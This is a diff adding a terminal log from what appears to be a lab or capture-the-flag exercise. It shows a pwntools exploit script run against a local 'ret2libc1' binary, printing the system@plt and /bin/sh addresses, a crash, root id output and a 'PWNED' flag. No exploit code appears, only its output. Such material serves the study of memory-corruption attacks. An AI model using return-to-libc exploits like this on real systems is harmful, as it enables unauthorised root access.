@@ -1,0 +1,17 @@
+$ cd basic/ret2libc1 && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] system@plt = 0x8048460, /bin/sh = 0x8048720
+[x] Starting local process '/lab/targets/ret2libc1'
+[+] Starting local process '/lab/targets/ret2libc1': pid 235
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 55B
+[x] Receiving all data: 122B
+[*] Process '/lab/targets/ret2libc1' stopped with exit code -11 (SIGSEGV) (pid 235)
+[+] Receiving all data: Done (122B)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2libc1
+qemu: uncaught target signal 11 (Segmentation fault) - core dumped
+
